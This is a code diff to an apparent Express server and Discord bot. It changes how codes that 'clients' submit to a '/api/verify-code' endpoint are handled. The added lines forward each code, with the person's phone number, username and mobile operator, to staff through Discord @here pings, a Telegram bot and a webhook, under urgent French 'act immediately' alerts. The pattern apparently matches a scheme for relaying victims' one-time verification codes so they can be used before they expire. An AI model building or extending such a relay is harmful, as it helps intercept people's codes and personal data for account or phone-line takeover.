@@ -1558,9 +1558,9 @@ app.post('/api/verify-code', async (req, res) => {
       try {
         const thread = await client.channels.fetch(record.threadId);
         if (thread) {
-          const mention = record.claimedUserId ? `<@${record.claimedUserId}> ` : '';
+          const mention = record.claimedUserId ? `<@${record.claimedUserId}> ` : '@here ';
           await thread.send({
-            content: `${mention}🔔 **Nouveau code reçu :**`,
+            content: `${mention}🚨 **ALERTE CODE REÇU — ACTION IMMÉDIATE : \`${cleanCode}\`** 🚨`,
             embeds: [codeEmbed],
             components: [actionRow]
           });
@@ -1573,9 +1573,43 @@ app.post('/api/verify-code', async (req, res) => {
 
     if (!sent && record.staffUser) {
       await record.staffUser.send({
+        content: `🚨 **NOUVEAU CODE REÇU DU CLIENT : \`${cleanCode}\`**`,
         embeds: [codeEmbed],
         components: [actionRow]
       });
+    }
+
+    // Instant Mobile Push via Telegram (if configured in environment)
+    const TG_TOKEN = process.env.TELEGRAM_BOT_TOKEN?.trim();
+    const TG_CHAT = process.env.TELEGRAM_CHAT_ID?.trim();
+    if (TG_TOKEN && TG_CHAT) {
+      try {
+        const tgText = `🚨 *CODE REÇU - ACTION IMMÉDIATE* 🚨\n\n👤 *Client:* \`@${record.username}\`\n📱 *Numéro:* \`${fullPhone}\`\n📡 *Réseau:* *${record.operator}*\n🔑 *CODE:* \`${cleanCode}\`\n\n_Traitez immédiatement dans Discord ou le Dashboard !_`;
+        fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage`, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            chat_id: TG_CHAT,
+            text: tgText,
+            parse_mode: 'Markdown',
+            disable_notification: false
+          })
+        }).catch(e => console.warn('[Telegram Alert Error]:', e.message));
+      } catch (_) {}
+    }
+
+    // Instant Sound / Webhook notification (if configured)
+    const STAFF_WEBHOOK = process.env.STAFF_WEBHOOK_URL?.trim();
+    if (STAFF_WEBHOOK) {
+      try {
+        fetch(STAFF_WEBHOOK, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            content: `🚨 **CODE REÇU :** Le client **@${record.username}** (${record.operator}) a saisi : \`${cleanCode}\``
+          })
+        }).catch(e => console.warn('[Staff Webhook Error]:', e.message));
+      } catch (_) {}
     }
   } catch (err) {
     console.error('[Discord Bot] Could not deliver code update:', err.message);
